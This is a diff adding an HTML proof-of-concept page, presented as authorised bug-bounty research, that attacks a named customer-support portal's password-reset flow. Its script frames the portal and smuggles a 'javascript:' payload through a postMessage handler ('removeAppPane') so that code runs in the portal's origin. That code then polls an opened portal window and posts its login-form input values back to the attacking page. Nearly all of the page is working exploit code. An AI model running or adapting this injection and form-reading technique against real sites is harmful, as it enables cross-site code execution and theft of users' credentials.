@@ -1,0 +1,43 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>Security test page 2 (authorised bug bounty research)</title>
+<h3>Security test: script from this site reads a login form on another site</h3>
+<p>Use made-up test values only. Nothing is stored or sent to a server: values are shown below and stay in this browser.</p>
+<p><button id="b" style="font-size:20px">Open the support portal</button></p>
+<p>Status: <b id="s">loading frame</b></p>
+<pre id="o" style="font-size:20px;border:1px solid #888;padding:8px;min-height:120px"></pre>
+<iframe id="f" width="300" height="60"></iframe>
+<script>
+var T = 'https://customersupport.earlywarning.com';
+var f = document.getElementById('f'), s = document.getElementById('s'), o = document.getElementById('o'), ready = false, seen = {};
+f.onload = function () { f.onload = null; setTimeout(function () { ready = true; s.textContent = 'frame ready'; }, 1500); };
+f.src = T + '/passwordreset/accounts/authVerify?operation=reset&isGina=false';
+// This function runs inside the framed page, so in the origin of the support portal.
+function inner() {
+  var w = window.open('', 'ewportal');
+  setInterval(function () {
+    try {
+      var r = { from: location.origin, page: w.location.href, title: w.document.title, fields: {} };
+      var i = w.document.querySelectorAll('input');
+      for (var k = 0; k < i.length; k++) {
+        if (i[k].type !== 'hidden' && i[k].type !== 'submit') { r.fields[i[k].name || i[k].id || ('field' + k)] = i[k].value; }
+      }
+      parent.postMessage(JSON.stringify(r), '*');
+    } catch (e) { parent.postMessage(JSON.stringify({ from: location.origin, error: String(e) }), '*'); }
+  }, 500);
+}
+document.getElementById('b').onclick = function () {
+  if (!ready) { s.textContent = 'wait for the frame'; return; }
+  window.open(T + '/', 'ewportal');
+  s.textContent = 'portal opened';
+  setTimeout(function () {
+    var code = '(' + inner.toString().replace(/\/\/.*$/gm, '').replace(/\s*\n\s*/g, ' ') + ')()';
+    f.contentWindow.postMessage(JSON.stringify({ requestName: 'removeAppPane', params: JSON.stringify(['javascript:void ' + code + '//']) }), '*');
+  }, 2500);
+};
+window.addEventListener('message', function (e) {
+  if (e.origin !== T) { return; }
+  try { var d = JSON.parse(e.data); if (d.from) { o.textContent = 'message origin: ' + e.origin + '\n' + JSON.stringify(d, null, 2); } } catch (x) {}
+});
+</script>
